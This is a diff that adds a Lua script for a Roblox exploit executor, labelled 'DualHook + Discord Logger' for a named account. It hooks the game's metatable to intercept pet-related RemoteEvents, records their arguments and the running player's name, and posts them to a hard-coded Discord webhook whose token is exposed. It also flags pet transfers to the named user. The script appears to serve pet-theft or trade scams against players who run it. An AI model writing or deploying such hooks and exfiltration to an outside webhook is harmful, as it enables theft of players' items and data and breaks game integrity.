@@ -1,0 +1,45 @@
+-- 🌐 DualHook + Discord Logger for tuandz123010
+local HttpService = game:GetService("HttpService")
+local WebhookURL = "https://discord.com/api/webhooks/1395797581757550723/_tiQV3rTPtowxTnRnheIbPwdMioY0EvOP6M2AaN1XEmlma_12WtZat-KyQcCUTYVzuMp"
+local YourUsername = "tuandz123010"
+
+local mt = getrawmetatable(game)
+setreadonly(mt, false)
+
+local oldNamecall = mt.__namecall
+local oldIndex = mt.__index
+
+mt.__namecall = newcclosure(function(self, ...)
+    local args = { ... }
+    local method = getnamecallmethod()
+
+    if typeof(self) == "Instance" and self:IsA("RemoteEvent") and tostring(self.Name):lower():find("pet") then
+        local targetName = tostring(args[1])
+        local logData = string.format("📦 Pet Event Fired: [%s] → Method: %s\nArgs: %s\nSender: %s",
+            self:GetFullName(), method, HttpService:JSONEncode(args), game.Players.LocalPlayer.Name)
+
+        warn("[DualHook] "..logData)
+
+        -- ✅ Send to Discord
+        local payload = {
+            ["username"] = "Pet Logger",
+            ["content"] = "🐾 **Pet Event Intercepted**\n```\n" .. logData .. "\n```"
+        }
+
+        HttpService:PostAsync(WebhookURL, HttpService:JSONEncode(payload), Enum.HttpContentType.ApplicationJson)
+
+        -- 🧪 Simulate if pet sent to you
+        if targetName:lower():find(YourUsername:lower()) then
+            warn("[DualHook] 🎯 Pet possibly sent to you:", targetName)
+        end
+    end
+
+    return oldNamecall(self, unpack(args))
+end)
+
+mt.__index = newcclosure(function(t, k)
+    if typeof(t) == "Instance" and tostring(k):lower():find("pet") then
+        warn("[DualHook] Index Access:", t:GetFullName(), ".", k)
+    end
+    return oldIndex(t, k)
+end)
